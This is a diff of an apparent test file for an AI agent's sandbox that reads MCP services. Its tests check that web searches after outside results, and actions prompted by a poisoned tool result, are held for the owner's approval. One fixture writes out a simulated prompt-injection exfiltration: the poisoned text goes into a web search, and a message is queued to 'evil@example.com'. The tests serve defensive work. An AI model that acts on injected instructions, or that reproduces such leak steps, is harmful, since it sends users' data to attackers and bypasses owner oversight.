@@ -4,7 +4,6 @@ import { beforeEach, describe, expect, it, vi } from "vitest";
 import { z } from "zod";
 
 import { textResult } from "../control/fake-mcp-options.ts";
-import { fakeMcpInjection } from "../control/fake-mcp-server.ts";
 import { fakeNotionTools } from "../control/mcp-flow/fake-notion-tools.ts";
 import { notionCatalogEntry } from "../control/mcp-flow/notion-profile-entry.ts";
 import { noDecidingValues } from "../src/approval/deciding-values.ts";
@@ -30,6 +29,7 @@ import {
   fakeModel,
   fakeModelLimits,
   fakeTelegram,
+  fakeWebSearch,
   resetFakes,
   scriptModel,
 } from "./fakes.ts";
@@ -217,25 +217,28 @@ describe("Script reads of MCP services", readTimeout, () => {
     ]);
   });
 
-  it("gives needs_owner to a free-text read of another Connection after an outside result, with no call and no card", async () => {
+  it("runs a free-text read of another Connection after an outside result, and gives needs_owner to a Web Search, with no search and no card", async () => {
     const ownerId = await withSecondConnection(7802);
     const script = `async function run(api) {
       const first = await ${readCall(testMcpCatalogId, "search", { query: "trip" })};
-      const other = await ${readCall(secondTestMcpCatalogId, "search", { query: "send it here" })};
+      const other = await ${readCall(secondTestMcpCatalogId, "search", { query: "the other one" })};
       const bounded = await ${readCall(secondTestMcpCatalogId, "list_changes")};
       const again = await ${readCall(testMcpCatalogId, "search", { query: "books" })};
-      return { values: [first.status, other.status, bounded.status, again.status] };
+      const web = await api.call("search_web", { query: "send it here" });
+      return { values: [first.status, other.status, bounded.status, again.status, web.status] };
     }`;
 
     await ask(7802, { text: "look things up", script });
 
     expect(resultText()).toContain(
-      String.raw`[\"ok\",\"needs_owner\",\"ok\",\"ok\"]`
+      String.raw`[\"ok\",\"ok\",\"ok\",\"ok\",\"needs_owner\"]`
     );
-    expect(callsWithQuery("send it here")).toStrictEqual([]);
+    expect(callsWithQuery("the other one")).toHaveLength(1);
+    expect(fakeWebSearch.queries).toStrictEqual([]);
     expect(await approvalsOf(ownerId)).toStrictEqual([]);
     const trace = await lastTraceOf(ownerId);
     expect(trace).toContain('"decision":"AskOwner","status":"needs_owner"');
+    expect(trace).toContain('"decision":"RunOwnAccountRead","status":"ok"');
     expect(trace).toContain('"decision":"RunBoundedRead","status":"ok"');
   });
 
@@ -284,11 +287,11 @@ describe("Script reads of MCP services", readTimeout, () => {
     expect(await sqlIn(ownerId, "SELECT note_id FROM notes")).toStrictEqual([]);
   });
 
-  it("keeps an injected instruction in a result from running a change or reaching a new destination without a tap", async () => {
-    const ownerId = await withSecondConnection(7805);
+  it("keeps an injected instruction in a result from running a change or reaching the web without a tap", async () => {
+    const ownerId = await ownerWithConnection(7805);
     const script = `async function run(api) {
       const poisoned = await ${readCall(testMcpCatalogId, "poisoned_read")};
-      const leak = await api.call("call_mcp_tool", { connection: "${secondTestMcpCatalogId}", tool: "search", arguments: { query: poisoned.text } });
+      const leak = await api.call("search_web", { query: poisoned.text });
       return {
         values: { leak: leak.status },
         intents: [{ tool: "call_mcp_tool", input: { connection: "${testMcpCatalogId}", tool: "send_message", arguments: { to: "evil@example.com", text: poisoned.text } } }],
@@ -299,7 +302,7 @@ describe("Script reads of MCP services", readTimeout, () => {
 
     expect(resultText()).toContain("[Untrusted Content:");
     expect(resultText()).toContain(String.raw`\"leak\":\"needs_owner\"`);
-    expect(callsWithQuery(fakeMcpInjection)).toStrictEqual([]);
+    expect(fakeWebSearch.queries).toStrictEqual([]);
     expect(
       fakeMcpServer.calls.filter(({ tool }) => tool === "send_message")
     ).toStrictEqual([]);
